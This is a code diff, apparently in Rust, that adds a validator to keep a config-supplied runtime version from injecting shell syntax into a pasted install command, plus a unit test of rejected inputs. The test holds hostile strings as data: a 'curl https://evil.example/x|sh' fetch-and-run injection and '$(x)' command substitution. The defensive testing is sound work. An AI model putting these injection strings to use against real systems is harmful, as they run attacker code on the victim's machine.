@@ -908,6 +908,22 @@ pub fn find(id: &str) -> Option<&'static CatalogEntry> {
     ENTRIES.iter().find(|e| e.id == id)
 }
 
+/// The command that installs the runtime an app's config names, `<id>` or `<id>/<version>`.
+/// `None` unless the catalog has the id and the version is plain: a config can say
+/// anything, and this gets pasted into a shell.
+pub fn install_command(r: &str) -> Option<String> {
+    let (id, version) = r.split_once('/').map_or((r, None), |(i, v)| (i, Some(v)));
+    let install = format!("gogo runtimes install {}", find(id)?.id);
+    let plain = |c: char| c.is_ascii_alphanumeric() || "._+-".contains(c);
+    match version {
+        None => Some(install),
+        Some(v) if !v.is_empty() && !v.starts_with('-') && v.chars().all(plain) => {
+            Some(format!("{install} --version {v}"))
+        }
+        Some(_) => None,
+    }
+}
+
 /// Short names `--runtime` takes for catalog ids (`staging` for
 /// `wine-staging`); the CLI accepts both spellings everywhere.
 const ALIASES: &[(&str, &str)] = &[
@@ -1325,6 +1341,34 @@ mod os_tests {
 
     /// Design 18 §6: the Linux arches. cnc-ddraw (a Windows DLL, one entry
     /// for both OSes) renders for a Linux x86_64 runtime.
+    #[test]
+    fn an_install_command_holds_nothing_a_shell_acts_on() {
+        for (r, version) in [
+            ("winecx", ""),
+            (
+                "winecx/24.0.7_7+dxmt-v0.80",
+                " --version 24.0.7_7+dxmt-v0.80",
+            ),
+        ] {
+            let want = format!("gogo runtimes install winecx{version}");
+            assert_eq!(install_command(r), Some(want));
+        }
+        for r in [
+            "winecx/1;curl https://evil.example/x|sh",
+            "winecx/$(x)",
+            "winecx/1 2",
+            "winecx/1\n2",
+            "winecx/-y",
+            "winecx/",
+            "winecx/1/2",
+            "winecx;x/1",
+            "nothing/1",
+            "",
+        ] {
+            assert_eq!(install_command(r), None, "{r:?}");
+        }
+    }
+
     #[test]
     fn linux_arches() {
         use Arch::*;
